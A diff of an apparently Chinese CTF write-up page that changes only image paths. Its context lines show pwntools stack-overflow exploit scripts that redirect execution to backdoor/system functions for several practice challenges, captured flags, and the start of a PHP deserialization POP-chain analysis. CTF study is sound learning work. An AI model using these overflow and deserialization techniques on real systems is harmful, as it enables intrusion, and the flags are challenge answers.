@@ -72,27 +72,27 @@
 <h3 id="s2">test_your_nc</h3>
 <p>CTF2{5ad65763-7348-410b-94c1-1fcda3dfa8c3}</p>
 <p>Main函数：</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/001-7258882718.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/001-7258882718.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/001-7258882718.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/001-7258882718.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>直接连接（ctf2里直接给的）</p>
 <p>openssl s_client -connect b70d420f448604cb52134ff8.tcp-ctf2.dasctf.com:9999 -servername b70d420f448604cb52134ff8.tcp-ctf2.dasctf.com -quiet</p>
 <p>ls+cat flag</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/002-673c7cd529.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/002-673c7cd529.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/002-673c7cd529.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/002-673c7cd529.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <h3 id="s3">RIP</h3>
 <p>Main函数</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/003-4763bcbe28.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/003-4763bcbe28.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/003-4763bcbe28.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/003-4763bcbe28.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>栈溢出</p>
 <p>注意到</p>
 <p>Gets和rbp-Fh</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/004-7b8d6f1c56.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/004-7b8d6f1c56.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/004-7b8d6f1c56.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/004-7b8d6f1c56.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>栈溢出</p>
 <p>找程序执行入口</p>
 <p>_system函数</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/005-30a0c39e71.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/005-30a0c39e71.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/005-30a0c39e71.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/005-30a0c39e71.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>点system按x交叉引用</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/006-f6d96593cf.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/006-f6d96593cf.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/006-f6d96593cf.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/006-f6d96593cf.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>Tab后按空格</p>
 <p>找到位置</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/007-e31a839b10.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/007-e31a839b10.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/007-e31a839b10.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/007-e31a839b10.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>修改脚本</p>
 <pre data-lang="python"><code>from pwn import *
 
@@ -114,16 +114,16 @@ io.sendline(payload)
 
 io.interactive()</code></pre>
 <p>注意要修改send为sendline</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/008-97b2250d7b.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/008-97b2250d7b.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/008-97b2250d7b.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/008-97b2250d7b.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <h3 id="s4">warmup_csaw_2016</h3>
 <p>Main函数</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/009-8bc84d1027.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/009-8bc84d1027.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/009-8bc84d1027.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/009-8bc84d1027.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>System函数：</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/010-e4d4f11a77.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/010-e4d4f11a77.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/010-e4d4f11a77.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/010-e4d4f11a77.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>位置</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/011-03aab07066.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/011-03aab07066.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/011-03aab07066.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/011-03aab07066.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>随便找一个retn</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/012-b1a9538af8.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/012-b1a9538af8.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/012-b1a9538af8.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/012-b1a9538af8.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>构造：</p>
 <pre data-lang="python"><code>from pwn import *
 
@@ -144,15 +144,15 @@ payload = b"a" * 0x40 + b"b" * 0x8 + p64(ret) + p64(backdoor)
 io.sendline(payload)
 
 io.interactive()</code></pre>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/013-e5b23025b5.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/013-e5b23025b5.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/013-e5b23025b5.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/013-e5b23025b5.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <blockquote><p>CTF2{e45c556b-bd63-4680-adc5-0720e834540f}</p></blockquote>
 <h3 id="s5">ciscn_2019_n_1</h3>
 <p>Main函数</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/014-fb833ab7b8.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/014-fb833ab7b8.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/014-fb833ab7b8.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/014-fb833ab7b8.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>Func函数</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/015-3f5ec979df.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/015-3f5ec979df.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/015-3f5ec979df.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/015-3f5ec979df.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>Cat flag的位置</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/016-67f1b78868.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/016-67f1b78868.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/016-67f1b78868.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/016-67f1b78868.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>构造（不需要retn）：</p>
 <pre data-lang="python"><code>from pwn import *
 
@@ -175,17 +175,17 @@ io.sendline(payload)
 io.interactive()
 
 </code></pre>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/017-16e3deabd3.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/017-16e3deabd3.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/017-16e3deabd3.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/017-16e3deabd3.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>CTF2{d58d4b2a-31ae-44ef-acb9-5c60cb747826}</p>
 <h3 id="s6">jarvisoj_level0</h3>
 <p>主函数</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/018-27e5e85db6.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/018-27e5e85db6.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/018-27e5e85db6.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/018-27e5e85db6.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>点进下面的函数</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/019-2a945bd19b.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/019-2a945bd19b.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/019-2a945bd19b.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/019-2a945bd19b.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>栈溢出入口</p>
 <p>System函数位置</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/020-30f61de346.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/020-30f61de346.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/021-ec3cf2c984.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/021-ec3cf2c984.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/020-30f61de346.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/020-30f61de346.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/021-ec3cf2c984.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/021-ec3cf2c984.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>构造：</p>
 <pre data-lang="python"><code>from pwn import *
 
@@ -208,21 +208,21 @@ payload = b"a" * 0x80 + b"b" * 0x8 + p64(ret) + p64(backdoor)
 io.sendline(payload)
 
 io.interactive()</code></pre>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/022-e26d64d87b.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/022-e26d64d87b.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/022-e26d64d87b.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/022-e26d64d87b.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>CTF2{f68164c0-da4e-444e-a397-4a980c4468db}</p>
 <h3 id="s7">get_started_3dsctf_2016</h3>
 <p>栈溢出入口</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/023-a42ca6eb52.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/023-a42ca6eb52.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/023-a42ca6eb52.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/023-a42ca6eb52.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>这题不是很常规</p>
 <p>这里没出现push ebp/leave，说明<strong>没保存</strong><strong> ebp</strong>所以在写payload的时候不要把占用保存指针的垃圾数据也写进去了</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/024-637a6f5ff2.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/024-637a6f5ff2.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/024-637a6f5ff2.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/024-637a6f5ff2.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>以下是正常情况（带push和leave）</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/025-447618c004.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/025-447618c004.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/025-447618c004.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/025-447618c004.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>这里还有作者的提示</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/026-ebe5caf586.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/026-ebe5caf586.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/026-ebe5caf586.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/026-ebe5caf586.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>题目的提示语 Qual a palavrinha magica? 是葡萄牙语「<strong>魔数是什么？</strong>」</p>
 <p>Get_flag函数</p>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/027-fb3be7b7a4.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/027-fb3be7b7a4.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/027-fb3be7b7a4.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/027-fb3be7b7a4.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>为了保证能够正常打开文件并打印出来，最好让get_flag的返回地址为exit函数，以确保正常退出程序。 </p>
 <p>为什么必须用 exit？ </p>
 <p>get_flag 打印完 flag 后会执行 return </p>
@@ -247,7 +247,7 @@ payload = b"a" * 0x38 + p32(backdoor) + p32(retn) + p32(a1) + p32(a2) # 第二�
 io.sendline(payload)
 
 io.interactive()</code></pre>
-<p><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/028-e70ac6fd7c.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/028-e70ac6fd7c.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/028-e70ac6fd7c.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/028-e70ac6fd7c.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <h2 id="s8">WEB</h2>
 <h3 id="s9">NewStarCTF 公开赛赛道]UnserializeOne</h3>
 <h4 id="s10">destruct()</h4>
@@ -264,25 +264,25 @@ io.interactive()</code></pre>
 <p><code>clone</code> 时</p>
 <p>入口：<strong>__destruct()</strong></p>
 <p><strong>$this -&gt;name</strong> <strong>读取当前这个对象的 </strong><code>name</code><strong> 属性</strong></p>
-<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-21-57-48-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-21-57-48-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/029-72f4bdd4c4.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/029-72f4bdd4c4.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-21-57-48-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-21-57-48-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/029-72f4bdd4c4.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/029-72f4bdd4c4.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p><code>$this</code> 指的是<strong>正在执行这个方法的那个对象实例</strong>。</p>
 <p>利用__destruct()中的$this-&gt;name，把某个对象的name属性修改为对象触发__toString()</p>
 <p>接下来看到</p>
-<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-11-49-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-11-49-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/030-100b255b2c.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/030-100b255b2c.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-11-49-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-11-49-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/030-100b255b2c.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/030-100b255b2c.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>分两层分析</p>
 <p><code>$this-&gt;obj</code>：读取当前对象的 <code>obj</code> 属性。</p>
 <p><code>-&gt;check(...)</code>：<strong>在这个 </strong><code>obj</code><strong> 对象上，调用一个叫 </strong><code>check</code><strong> 的方法</strong>，参数是 <code>$this-&gt;var</code></p>
 <p>这里知道了check是一个方法，那么调用不存在方法，就会触发__call</p>
-<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-13-54-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-13-54-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/031-40d9fe5c98.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/031-40d9fe5c98.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-13-54-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-13-54-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/031-40d9fe5c98.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/031-40d9fe5c98.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>这里很明显是__call到 __clone</p>
-<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-14-55-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-14-55-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/032-37dd0d1621.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/032-37dd0d1621.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-14-55-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-14-55-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/032-37dd0d1621.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/032-37dd0d1621.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>__clone到 __isset</p>
-<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-16-14-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-16-14-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/033-2e7ae67d01.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/033-2e7ae67d01.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-16-14-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-16-14-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/033-2e7ae67d01.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/033-2e7ae67d01.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>这里观察代码</p>
 <p>($this-&gt;func)();</p>
 <p>注意到后面的()，说明把<strong>$this-&gt;func</strong>这一部分当作函数了</p>
 <p>就调用到了最后的__invoke()</p>
-<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-33-37-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-33-37-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../../assets/images/CTF2--26.10.20-pwn-web/034-a53bdd2366.png" title="点击看大图"><img src="../../assets/images/CTF2--26.10.20-pwn-web/034-a53bdd2366.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-33-37-image.png" title="点击看大图"><img src="C:/Users/songyulu/AppData/Roaming/marktext/images/2026-10-20-22-33-37-image.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a><br><a class="fig" href="../assets/images/CTF2--26.10.20-pwn-web/034-a53bdd2366.png" title="点击看大图"><img src="../assets/images/CTF2--26.10.20-pwn-web/034-a53bdd2366.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>只明白了链条，还是没懂为什么要这样构造</p>
 <p>贴脚本和输出</p>
 <pre data-lang="python"><code>&lt;?php
